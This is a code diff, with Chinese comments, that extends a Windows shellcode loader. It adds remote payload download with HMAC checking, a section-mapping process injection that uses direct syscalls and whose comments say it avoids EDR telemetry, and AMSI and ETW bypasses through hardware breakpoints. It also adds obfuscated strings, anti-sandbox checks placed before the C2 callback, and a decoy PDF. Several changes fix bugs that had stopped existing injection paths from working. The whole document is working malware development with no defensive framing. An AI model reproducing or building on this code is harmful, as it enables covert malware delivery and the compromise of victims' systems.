+        if (!pRead(req, buf + len, 8192, &got) || got == 0) break;
         len += got;
     }
-    pClose(r);
-    pClose(h);
+    pClose(req); pClose(conn); pClose(sess);
     logf_("[R] 下载完成: %lu bytes", (unsigned long)len);
-    if (len < 16 || buf[0] == '<' || (len > 4 && memcmp(buf, "HTTP", 4) == 0)) {
-        logf_("[R] 返回内容不像载荷 (首字节 0x%02X) -- 检查 URL 是否指向上传的 .payload",
-              len ? buf[0] : 0);
-        free(buf);
-        return NULL;
+
+#if defined(PAYLOAD_HMAC)
+    /* 头部: [4B magic MLP1][8B 明文长度 LE][32B HMAC-SHA256][密文...] */
+    static const unsigned char MAGIC[4] = { 0x4D,0x4C,0x50,0x31 };
+    if (len < 44 || memcmp(buf, MAGIC, 4)) {
+        logf_("[R] 载荷头无效"); free(buf); return NULL;
     }
-    logf_("[R] 头部: %02X %02X %02X %02X %02X %02X %02X %02X",
-          buf[0], buf[1], buf[2], buf[3], buf[4], buf[5], buf[6], buf[7]);
+    unsigned long long claimed = 0;
+    for (int i = 0; i < 8; i++) claimed |= ((unsigned long long)buf[4+i]) << (i*8);
+    if (claimed + 44 != len) { logf_("[R] 载荷长度不符"); free(buf); return NULL; }
+    unsigned char mac[32];
+    hmac_sha256(g_hmac_key, buf + 44, (size_t)claimed, mac);
+    if (memcmp(mac, buf + 12, 32)) { logf_("[R] HMAC 校验失败"); free(buf); return NULL; }
+    memmove(buf, buf + 44, (size_t)claimed);
+    len = (size_t)claimed;
+    logf_("[R] HMAC OK");
+#else
+    if (len < 16 || buf[0] == '<' || (len > 4 && memcmp(buf, "HTTP", 4) == 0)) {
+        logf_("[R] 返回内容不像载荷 (首字节 0x%02X)", len ? buf[0] : 0);
+        free(buf); return NULL;
+    }
+#endif
     *out_len = len;
     return buf;
 }
@@ -1132,15 +1928,15 @@ static BYTE *download_to_memory(HMODULE k32, const char *url, size_t *out_len)
     const char *p = url;
     while (p && *p) {
         const char *bar = strchr(p, '|');
-        size_t n = bar ? (size_t)(bar - p) : strlen(p);
-        if (n > 0 && n < sizeof(one)) {
-            memcpy(one, p, n);
-            one[n] = 0;
+        size_t nn = bar ? (size_t)(bar - p) : strlen(p);
+        if (nn > 0 && nn < sizeof(one)) {
+            memcpy(one, p, nn);
+            one[nn] = 0;
             for (int attempt = 0; attempt < 2; attempt++) {
                 size_t got = 0;
                 BYTE *b = download_one(k32, one, ua, &got);
                 if (b) { *out_len = got; return b; }
-                logf_("[R] 重试 %s (%d/2)", one, attempt + 1);
+                logf_("[R] 重试 %d/2", attempt + 1);
             }
         }
         p = bar ? bar + 1 : NULL;
@@ -1148,32 +1944,13 @@ static BYTE *download_to_memory(HMODULE k32, const char *url, size_t *out_len)
     return NULL;
 }
 
-/* 侧载 URL: exe 同目录放一个 payload.url 即可临时改地址, 免重新生成 */
+/* 侧载 URL 覆盖（保留旧接口，用新 read_sidecar）: "payload.url" XOR 0x5A */
 static int read_url_sidecar(HMODULE k32, char *out, size_t cap)
 {
-    typedef DWORD (WINAPI *fnGetModuleFileNameA)(HMODULE, LPSTR, DWORD);
-    fnGetModuleFileNameA gmf = (fnGetModuleFileNameA)R(k32, "GetModuleFileNameA");
-    if (!gmf) return 0;
-    char path[512];
-    DWORD n = gmf(NULL, path, (DWORD)sizeof(path));
-    if (n == 0 || n >= sizeof(path)) return 0;
-    for (int i = (int)n - 1; i >= 0; i--)
-        if (path[i] == '\\' || path[i] == '/') { path[i + 1] = 0; break; }
-
-    const char *suffix = "payload.url";
-    size_t pl = strlen(path), sl = strlen(suffix);
-    if (pl + sl + 1 >= sizeof(path)) return 0;
-    memcpy(path + pl, suffix, sl + 1);
-
-    FILE *f = fopen(path, "r");
-    if (!f) return 0;
-    if (!fgets(out, (int)cap, f)) { fclose(f); return 0; }
-    fclose(f);
-    size_t l = strlen(out);
-    while (l && (out[l - 1] == '\n' || out[l - 1] == '\r' ||
-                 out[l - 1] == ' '  || out[l - 1] == '\t'))
-        out[--l] = 0;
-    return l > 0;
+    static const unsigned char obf[] = {
+        0x2a,0x3b,0x23,0x36,0x35,0x3b,0x3e,0x74,0x2f,0x28,0x36
+    }; /* "payload.url" ^ 0x5A */
+    return read_sidecar(k32, obf, sizeof(obf), 0x5A, out, cap);
 }
 #endif /* USE_REMOTE */
 
@@ -1211,7 +1988,7 @@ static void exec_payload(HMODULE k32, void *exec, const char *mode)
 
     if (strcmp(mode, "callback") == 0) {
         pLoadLibraryA lla = (pLoadLibraryA)R(k32, "LoadLibraryA");
-        if (!lla) fatal("LoadLibraryA resolve failed");
+        if (!lla) fatal("loader api resolve failed");
         unsigned pick = GetTickCount() % 3;
         if (pick == 0) {
             pEnumFontFamiliesExW efe = (pEnumFontFamiliesExW)
@@ -1307,7 +2084,7 @@ void chacha20_apply(BYTE *data, size_t len, const BYTE *key, const BYTE *nonce)
  *  - INJECT_EARLYBIRD: 挂起启动新进程, APC 后 Resume                    *
  *  三者都要求 embed 源里提供 g_inject_target。                          *
  * ===================================================================== */
-#if defined(INJECT_REMOTE) || defined(INJECT_APC) || defined(INJECT_EARLYBIRD)
+#if defined(INJECT_REMOTE) || defined(INJECT_APC) || defined(INJECT_EARLYBIRD) || defined(INJECT_SECTION)
 extern "C" const char *g_inject_target;
 
 static void to_wide(const char *s, WCHAR *out, int cap)
@@ -1365,6 +2142,7 @@ static int inject_payload(HMODULE k32, void *buf, size_t len)
 
     HANDLE proc = NULL, thread = NULL;
     int created = 0;
+    int ok = 0;                 /* 只有真的把执行交出去才置 1 */
     DWORD pid = 0;
 
 #if defined(INJECT_EARLYBIRD)
@@ -1383,15 +2161,20 @@ static int inject_payload(HMODULE k32, void *buf, size_t len)
     pid = find_pid(k32, g_inject_target);
     if (!pid) { logf_("[I] target process not found: %s", g_inject_target); return 0; }
     proc = op(PROCESS_ALL_ACCESS, FALSE, pid);
-    if (!proc) { logf_("[I] OpenProcess(%lu) failed %lu", (unsigned long)pid, (unsigned long)GetLastError()); return 0; }
+    if (!proc) { logf_("[I] open(%lu) failed %lu", (unsigned long)pid, (unsigned long)GetLastError()); return 0; }
     logf_("[I] target %s pid=%lu", g_inject_target, (unsigned long)pid);
 #endif
 
     void *remote = vae(proc, NULL, len, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
-    if (!remote) { logf_("[I] VirtualAllocEx failed"); if (created) { fnCH ch = (fnCH)R(k32, "CloseHandle"); if (ch) { ch(proc); ch(thread); } } else { fnCH ch = (fnCH)R(k32, "CloseHandle"); if (ch) ch(proc); } return 0; }
+    if (!remote) { logf_("[I] alloc-ex failed"); if (created) { fnCH ch = (fnCH)R(k32, "CloseHandle"); if (ch) { ch(proc); ch(thread); } } else { fnCH ch = (fnCH)R(k32, "CloseHandle"); if (ch) ch(proc); } return 0; }
     SIZE_T wrote = 0;
     if (!wpm(proc, remote, buf, len, &wrote) || wrote != len) {
-        logf_("[I] WriteProcessMemory %lu/%lu", (unsigned long)wrote, (unsigned long)len);
+        logf_("[I] write %lu/%lu -> 放弃注入", (unsigned long)wrote, (unsigned long)len);
+        {
+            fnCH ch = (fnCH)R(k32, "CloseHandle");
+            if (ch) { ch(proc); if (created) ch(thread); }
+        }
+        return 0;
     }
 
 #if defined(INJECT_EARLYBIRD)
@@ -1401,6 +2184,7 @@ static int inject_payload(HMODULE k32, void *buf, size_t len)
         logf_("[I] ResumeThread failed");
     } else {
         logf_("[I] earlybird injected @ %p", remote);
+        ok = 1;
     }
 #elif defined(INJECT_APC)
     {
@@ -1421,7 +2205,10 @@ static int inject_payload(HMODULE k32, void *buf, size_t len)
                     do {
                         if (te.th32OwnerProcessID != pid) continue;
                         HANDLE th = ot(THREAD_SET_CONTEXT, FALSE, te.th32ThreadID);
-                        if (!th) th = ot(0x0002, FALSE, te.th32ThreadID); /* THREAD_SET_CONTEXT */
+                        /* 回退：THREAD_ALL_ACCESS。旧代码这里是 0x0002 并注释成
+                         * THREAD_SET_CONTEXT —— 0x0002 其实是 THREAD_SUSPEND_RESUME，
+                         * QueueUserAPC 用它会直接失败。 */
+                        if (!th) th = ot(0x1F03FF, FALSE, te.th32ThreadID);
                         if (th) {
                             if (qapc((PAPCFUNC)remote, th, 0)) queued++;
                             fnCH ch = (fnCH)R(k32, "CloseHandle");
@@ -1434,6 +2221,9 @@ static int inject_payload(HMODULE k32, void *buf, size_t len)
             }
         }
         logf_("[I] APC queued on %d thread(s) @ %p", queued, remote);
+        /* 一条都没排上 = 没有任何线程会执行它。旧实现照样 return 1，
+         * 调用方于是认为"注入成功"直接退出，payload 从未运行。 */
+        ok = (queued > 0);
     }
 #else
     if (crt) {
@@ -1442,19 +2232,144 @@ static int inject_payload(HMODULE k32, void *buf, size_t len)
             logf_("[I] remote thread @ %p", remote);
             fnCH ch = (fnCH)R(k32, "CloseHandle");
             if (ch) ch(th);
+            ok = 1;
         } else {
-            logf_("[I] CreateRemoteThread failed %lu", (unsigned long)GetLastError());
+            logf_("[I] remote thread failed %lu", (unsigned long)GetLastError());
         }
+    } else {
+        logf_("[I] CreateRemoteThread 解析失败");
     }
 #endif
 
     if (created) {
         fnCH ch = (fnCH)R(k32, "CloseHandle");
         if (ch) { ch(proc); ch(thread); }
+    } else if (proc) {
+        fnCH ch = (fnCH)R(k32, "CloseHandle");
+        if (ch) ch(proc);
     }
-    return 1;
+    return ok;
 }
 #endif /* INJECT_* */
+
+#if defined(INJECT_SECTION) && defined(_WIN64)
+/* --------------------------------------------------------------------- *
+ *  [I-s] Section 映射注入（v1.6）                                        *
+ *  与 remote/apc/earlybird 的关键区别：                                  *
+ *   - 不调用 WriteProcessMemory（ETW-TI 与多数 EDR 的必打点）            *
+ *   - 不需要"先 RW 再改 RX"的两段式保护变化                              *
+ *   - payload 以 PAGE_EXECUTE_READ 直接映射进目标，落地即不可写          *
+ *  OpenProcess / 建线程也全部走 syscall stub。                          *
+ * --------------------------------------------------------------------- */
+typedef struct _ML_OBJA {
+    ULONG  Length;
+    HANDLE RootDirectory;
+    PVOID  ObjectName;
+    ULONG  Attributes;
+    PVOID  SecurityDescriptor;
+    PVOID  SecurityQualityOfService;
+} ML_OBJA;
+
+typedef struct _ML_CID { HANDLE UniqueProcess; HANDLE UniqueThread; } ML_CID;
+
+typedef LONG (NTAPI *fnNtOpenProcess_M)(PHANDLE, ULONG, ML_OBJA *, ML_CID *);
+typedef LONG (NTAPI *fnNtCreateSection_M)(PHANDLE, ULONG, ML_OBJA *, PLARGE_INTEGER,
+                                          ULONG, ULONG, HANDLE);
+typedef LONG (NTAPI *fnNtMapView_M)(HANDLE, HANDLE, PVOID *, ULONG_PTR, SIZE_T,
+                                    PLARGE_INTEGER, PSIZE_T, ULONG, ULONG, ULONG);
+typedef LONG (NTAPI *fnNtCreateThreadEx_M)(PHANDLE, ULONG, ML_OBJA *, HANDLE, PVOID,
+                                           PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef LONG (NTAPI *fnNtUnmap_M)(HANDLE, PVOID);
+
+static int inject_section(HMODULE k32, void *buf, size_t len)
+{
+    DWORD pid = find_pid(k32, g_inject_target);
+    if (!pid) { logf_("[I] section: 目标进程未运行: %s", g_inject_target); return 0; }
+
+    LONG s_op = resolve_ssn("NtOpenProcess");
+    LONG s_cs = resolve_ssn("NtCreateSection");
+    LONG s_mv = resolve_ssn("NtMapViewOfSection");
+    LONG s_ct = resolve_ssn("NtCreateThreadEx");
+    LONG s_um = resolve_ssn("NtUnmapViewOfSection");
+    if (s_op < 0 || s_cs < 0 || s_mv < 0 || s_ct < 0) {
+        logf_("[I] section: SSN 解析失败 op=%ld cs=%ld mv=%ld ct=%ld",
+              s_op, s_cs, s_mv, s_ct);
+        return 0;
+    }
+    fnNtOpenProcess_M    f_op = (fnNtOpenProcess_M)   make_stub(s_op, k32);
+    fnNtCreateSection_M  f_cs = (fnNtCreateSection_M) make_stub(s_cs, k32);
+    fnNtMapView_M        f_mv = (fnNtMapView_M)       make_stub(s_mv, k32);
+    fnNtCreateThreadEx_M f_ct = (fnNtCreateThreadEx_M)make_stub(s_ct, k32);
+    fnNtUnmap_M          f_um = (s_um >= 0) ? (fnNtUnmap_M)make_stub(s_um, k32) : NULL;
+    if (!f_op || !f_cs || !f_mv || !f_ct) { logf_("[I] section: stub 构造失败"); return 0; }
+
+    ML_OBJA oa;
+    memset(&oa, 0, sizeof(oa));
+    oa.Length = sizeof(oa);
+    ML_CID cid;
+    cid.UniqueProcess = (HANDLE)(ULONG_PTR)pid;
+    cid.UniqueThread  = NULL;
+
+    typedef BOOL (WINAPI *fnCHs)(HANDLE);
+    fnCHs fch = (fnCHs)R_H(k32, djb2("CloseHandle"));
+
+    HANDLE hp = NULL, hsec = NULL, ht = NULL;
+    PVOID local = NULL, remote = NULL;
+    int ok = 0;
+
+    /* 所有失败路径统一走 done: 释放已取得的句柄/视图。
+     * 旧实现三条早退都不关 hp/hsec/ht，一轮注入失败就在进程里留下 2~3 个
+     * 内核对象句柄（重复尝试会累积到句柄表上限）。 */
+    if (f_op(&hp, 0x1FFFFFu /* PROCESS_ALL_ACCESS */, &oa, &cid) != 0 || !hp) {
+        logf_("[I] section: open 失败");
+        goto done;
+    }
+    {
+        LARGE_INTEGER msz;
+        msz.QuadPart = (LONGLONG)len;
+        if (f_cs(&hsec, 0xF001Fu /* SECTION_ALL_ACCESS */, &oa, &msz,
+                 PAGE_EXECUTE_READWRITE, 0x08000000UL /* SEC_COMMIT */, NULL) != 0 || !hsec) {
+            logf_("[I] section: create 失败");
+            goto done;
+        }
+    }
+    {
+        SIZE_T vsz = len;
+        if (f_mv(hsec, (HANDLE)-1, &local, 0, 0, NULL, &vsz, 2 /* ViewUnmap */, 0,
+                 PAGE_READWRITE) != 0 || !local) {
+            logf_("[I] section: 本地映射失败");
+            goto done;
+        }
+    }
+    memcpy(local, buf, len);
+    {
+        SIZE_T vsz = len;
+        if (f_mv(hsec, hp, &remote, 0, 0, NULL, &vsz, 2, 0, PAGE_EXECUTE_READ) != 0 || !remote) {
+            logf_("[I] section: 远程映射失败");
+            goto done;
+        }
+    }
+    if (f_um) f_um((HANDLE)-1, local);       /* 本地视图用完即撤 */
+    local = NULL;
+
+    if (f_ct(&ht, 0x1FFFFFu, NULL, hp, remote, NULL, 0, 0, 0, 0, NULL) != 0 || !ht) {
+        logf_("[I] section: thread 失败");
+        goto done;
+    }
+    logf_("[I] section 注入成功 pid=%lu remote=%p", (unsigned long)pid, remote);
+    ok = 1;
+
+done:
+    /* 本地视图若还挂着（任一失败点），一并撤掉 */
+    if (local && f_um) f_um((HANDLE)-1, local);
+    if (fch) {
+        if (ht) fch(ht);
+        if (hsec) fch(hsec);
+        if (hp) fch(hp);
+    }
+    return ok;
+}
+#endif /* INJECT_SECTION && _WIN64 */
 
 /* ===================================================================== *
  *  main                                                                 *
@@ -1549,8 +2464,15 @@ static void open_decoy(HMODULE k32)
     for (DWORD i = 0; i < en; i++)
         if (exe[i] == '\\' || exe[i] == '/') base = exe + i + 1;
     char name[256];
+    /* 按**最后一个** '.' 截断：旧实现找第一个 '.'，exe 名叫 my.tool.exe 时
+     * 会释放出 my.pdf，与"点哪个开哪个"的意图不符。 */
+    size_t base_len = strlen(base);
+    size_t dot = base_len;
+    for (size_t i = base_len; i > 0; i--) {
+        if (base[i - 1] == '.') { dot = i - 1; break; }
+    }
     size_t k = 0;
-    while (base[k] && base[k] != '.' && k < sizeof(name) - 8) { name[k] = base[k]; k++; }
+    for (size_t i = 0; i < dot && k < sizeof(name) - 8; i++) { name[k] = base[i]; k++; }
     const char *ext = ".pdf";
     for (size_t j = 0; ext[j]; j++) name[k++] = ext[j];
     name[k] = 0;
@@ -1602,7 +2524,7 @@ static int loader_main(int argc, char **argv)
 #endif
 
 #if defined(ENC_UUID) || defined(ENC_B64) || defined(ENC_B32) || \
-    defined(ENC_CHUNK) || defined(ENC_RAW) || defined(USE_REMOTE)
+    defined(ENC_CHUNK) || defined(ENC_RAW) || defined(USE_REMOTE) || defined(USE_LOCAL)
     if (argc >= 2) mode = argv[1];              /* 运行期可覆盖(仅控制台版有意义) */
 #else
     if (argc < 2) {
@@ -1618,6 +2540,19 @@ static int loader_main(int argc, char **argv)
     if (!g_mb) {
         pLoadLibraryA lla = (pLoadLibraryA)R(k32, "LoadLibraryA");
         if (lla) g_mb = (pMessageBoxA)api_by_hash(lla("user32.dll"), djb2("MessageBoxA"));
+    }
+
+    /* --- 0. 前置门禁：在任何下载 / 解密 / 诱饵动作之前判定环境 ---
+     * 关键：remote 模式下若把 guard 放在第 7 步，沙箱里 C2 早已回连。
+     * 这里提前拦截，命中即退出，沙箱只看到一次进程创建。 */
+    if (!verify_only()) {
+#if defined(GUARD_FILE)
+        if (!guard_check(k32)) fatal("guard check failed (pre)");
+#endif
+        if (!anti_analysis(k32)) fatal("bad environment (pre)");
+#if defined(BEACON_DELAY)
+        { pSleep pre = (pSleep)R(k32, "Sleep"); if (pre) pre(g_beacon_delay_ms); }
+#endif
     }
 
 #if defined(DECOY_PDF)
@@ -1640,7 +2575,14 @@ static int loader_main(int argc, char **argv)
     unsigned char key = 0;                    /* 分块模式每块自带密钥 */
 #elif defined(USE_REMOTE)
     size_t dlen = 0;
+#if defined(STROB)
+    /* URL 以内嵌密文形式存在，运行时解码到栈缓冲 */
+    char url_buf[512];
+    deobf_a4(g_remote_url_obf, g_remote_url_n, g_remote_url_k, url_buf, sizeof(url_buf));
+    const char *url = url_buf;
+#else
     const char *url = g_remote_url;
+#endif
     char ubuf[512];
     if (read_url_sidecar(k32, ubuf, sizeof(ubuf))) {
         url = ubuf;
@@ -1648,6 +2590,22 @@ static int loader_main(int argc, char **argv)
     }
     BYTE *rbuf = download_to_memory(k32, url, &dlen);
     if (!rbuf) fatal("远程下载失败");
+    size_t alloc = dlen;
+    unsigned char key = g_embed_key;
+#elif defined(USE_LOCAL)
+    size_t dlen = 0;
+    /* 侧载路径覆盖：exe 同目录 payload.path（XOR 0x37 混淆） */
+    const char *lp = g_local_path;
+    char lbuf[512];
+    static const unsigned char obf_path[] = {
+        0x47,0x56,0x4e,0x5b,0x58,0x56,0x53,0x19,0x47,0x56,0x43,0x5f
+    }; /* "payload.path" ^ 0x37 */
+    if (read_sidecar(k32, obf_path, sizeof(obf_path), 0x37, lbuf, sizeof(lbuf))) {
+        lp = lbuf;
+        logf_("[L] 使用侧载 payload.path 覆盖内置路径");
+    }
+    BYTE *rbuf = read_local_payload(k32, lp, &dlen);
+    if (!rbuf) fatal("外置载荷读取失败");
     size_t alloc = dlen;
     unsigned char key = g_embed_key;
 #else
@@ -1675,6 +2633,15 @@ static int loader_main(int argc, char **argv)
 #endif
 #ifdef HARDEN_AMSI
         patch_amsi(k32);                         /* E2c */
+#endif
+#if defined(HARDEN_AMSI_HWBP) || defined(HARDEN_ETW_HWBP)
+        /* E2d：硬件断点式，不写代码字节 */
+  #ifdef HARDEN_AMSI_HWBP
+        amsi_hwbp(k32);
+  #endif
+  #ifdef HARDEN_ETW_HWBP
+        etw_hwbp(k32);
+  #endif
 #endif
 #ifdef HARDEN_INDIRECT
         g_gadget = find_syscall_gadget(g_nt);    /* E3 */
@@ -1726,7 +2693,7 @@ static int loader_main(int argc, char **argv)
 #endif
     if (!work) {
         pVirtualAlloc va = (pVirtualAlloc)R(k32, "VirtualAlloc");
-        if (!va) fatal("VirtualAlloc resolve failed");
+        if (!va) fatal("alloc api resolve failed");
         work = va(NULL, alloc, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
     }
     if (!work) fatal("alloc failed");
@@ -1752,9 +2719,9 @@ static int loader_main(int argc, char **argv)
         }
         txt[o] = 0;
 #if defined(ENC_B64)
-        size_t dn = b64_decode(txt, o, (BYTE *)work);
+        size_t dn = b64_decode(txt, o, (BYTE *)work, dlen);
 #else
-        size_t dn = b32_decode(g_b32_alpha, txt, o, (BYTE *)work);
+        size_t dn = b32_decode(g_b32_alpha, txt, o, (BYTE *)work, dlen);
 #endif
         memset(txt, 0, tl);
         free(txt);
@@ -1767,6 +2734,9 @@ static int loader_main(int argc, char **argv)
         for (unsigned int i = 0; i < g_chunk_n; i++) {
             unsigned int n = g_chunk_lens[i];
             unsigned char k = g_chunk_keys[i];
+            /* 长度表来自产物自身的 .rdata，可被就地篡改；越界即堆溢出 */
+            if (o > alloc) break;
+            if ((size_t)n > alloc - o) n = (unsigned int)(alloc - o);
             BYTE *dst = (BYTE *)work + o;
             if (g_chunk_flags[i] & 1) {          /* 倒序存放的块 */
                 for (unsigned int j = 0; j < n; j++)
@@ -1787,6 +2757,11 @@ static int loader_main(int argc, char **argv)
     memset(rbuf, 0, alloc);
     free(rbuf);
     logf_("[4] copied (remote)");
+#elif defined(USE_LOCAL)
+    memcpy(work, rbuf, alloc);
+    memset(rbuf, 0, alloc);
+    free(rbuf);
+    logf_("[4] copied (local external)");
 #else
     memcpy(work, fbuf, alloc);
     memset(fbuf, 0, alloc);            /* 抹掉源缓冲 */
@@ -1831,9 +2806,9 @@ static int loader_main(int argc, char **argv)
     }
 #endif
     if (!flipped) {
-        if (!vp) fatal("VirtualProtect resolve failed");
+        if (!vp) fatal("protect api resolve failed");
         if (!vp(work, alloc, target_prot, &old))
-            logf_("[6] VirtualProtect failed %lu", (unsigned long)GetLastError());
+            logf_("[6] protect failed %lu", (unsigned long)GetLastError());
     }
     logf_("[6] RW -> %s @ %p (%s)", prot_name, work, flipped ? "syscall" : "kernel32");
 
@@ -1857,11 +2832,18 @@ static int loader_main(int argc, char **argv)
     }
 #endif
 
-    /* --- 7. 环境检查 + 抖动 [V3-3] --- */
-    if (!verify_only() && !anti_analysis(k32)) fatal("bad environment (strict)");
+    /* --- 7. 抖动 [V3-3] ---
+     * guard/anti 已前移到第 0 步（下载/解密之前），此处不再重复调用，
+     * 避免重复的 Sleep 延迟与重复评分。仅保留执行前抖动打断时序关联。 */
     {
         pSleep slp = (pSleep)R(k32, "Sleep");
-        DWORD j = 300 + (GetTickCount() % 700);
+#ifndef JITTER_BASE
+#define JITTER_BASE 300
+#endif
+#ifndef JITTER_SPAN
+#define JITTER_SPAN 700
+#endif
+        DWORD j = (DWORD)JITTER_BASE + (GetTickCount() % (DWORD)JITTER_SPAN);
         logf_("[7] jitter sleep %lu ms", (unsigned long)j);
         if (slp) slp(j);
     }
@@ -1873,7 +2855,13 @@ static int loader_main(int argc, char **argv)
         return 0;
     }
 
-#if defined(INJECT_REMOTE) || defined(INJECT_APC) || defined(INJECT_EARLYBIRD)
+#if defined(INJECT_SECTION) && defined(_WIN64)
+    if (inject_section(k32, work, dlen)) {
+        logf_("[I] section-injected, skip local execution");
+        return 0;
+    }
+    logf_("[I] section injection failed -> fallback to local");
+#elif defined(INJECT_REMOTE) || defined(INJECT_APC) || defined(INJECT_EARLYBIRD)
     if (inject_payload(k32, work, dlen)) {
         logf_("[I] injected, skip local execution");
         return 0;
